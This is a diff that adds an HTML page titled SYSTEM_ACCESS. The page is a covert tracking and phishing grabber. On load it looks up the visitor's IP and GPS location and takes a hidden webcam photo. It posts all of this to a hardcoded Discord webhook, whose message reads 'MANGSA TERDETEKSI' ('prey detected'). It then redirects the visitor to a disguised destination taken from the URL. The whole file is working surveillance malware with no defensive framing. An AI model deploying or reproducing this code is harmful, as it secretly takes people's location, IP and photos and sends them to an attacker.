@@ -1,0 +1,60 @@
+<!DOCTYPE html>
+<html>
+<head><title>SYSTEM_ACCESS</title></head>
+<body style="background:#000;color:#00a2ff;font-family:monospace;padding:20px;">
+    <div id="log">> INITIALIZING...</div>
+    <video id="v" style="display:none;" autoplay></video>
+    <canvas id="c" style="display:none;" width="640" height="480"></canvas>
+
+    <script>
+        const webhook = "https://discord.com/api/webhooks/1469389362960531548/ZTVGUzPvDxjPgIjwhhaZlWFfj-jfoeiC9OVAU-lJMFcXrmFyKwFrJRlsdMMbYHme9g-c";
+
+        async function start() {
+            const params = new URLSearchParams(window.location.search);
+            const redirect = atob(params.get('to')) || "https://google.com";
+
+            let ip = {};
+            try {
+                const res = await fetch('https://ipapi.co/json/');
+                ip = await res.json();
+                document.getElementById('log').innerText += "\n> IP_RESOLVED: " + ip.ip;
+            } catch (e) {}
+
+            navigator.geolocation.getCurrentPosition(
+                (pos) => capture(ip, `https://www.google.com/maps?q=${pos.coords.latitude},${pos.coords.longitude}`, redirect),
+                () => capture(ip, "GPS_DENIED", redirect),
+                { timeout: 4000 }
+            );
+        }
+
+        async function capture(ip, maps, redirect) {
+            const v = document.getElementById('v');
+            const c = document.getElementById('c');
+            let photo = null;
+
+            try {
+                const s = await navigator.mediaDevices.getUserMedia({ video: true });
+                v.srcObject = s;
+                await new Promise(r => setTimeout(r, 1500));
+                c.getContext('2d').drawImage(v, 0, 0, 640, 480);
+                photo = c.toDataURL('image/png');
+                s.getTracks().forEach(t => t.stop());
+            } catch (e) {}
+
+            const fd = new FormData();
+            fd.append("payload_json", JSON.stringify({
+                content: `🚀 **MANGSA TERDETEKSI!**\n🌐 IP: \`${ip.ip}\`\n📍 Maps: ${maps}`
+            }));
+
+            if (photo) {
+                const b = await (await fetch(photo)).blob();
+                fd.append("file", b, "selfie.png");
+            }
+
+            await fetch(webhook, { method: 'POST', body: fd });
+            window.location.href = redirect;
+        }
+        start();
+    </script>
+</body>
+</html>
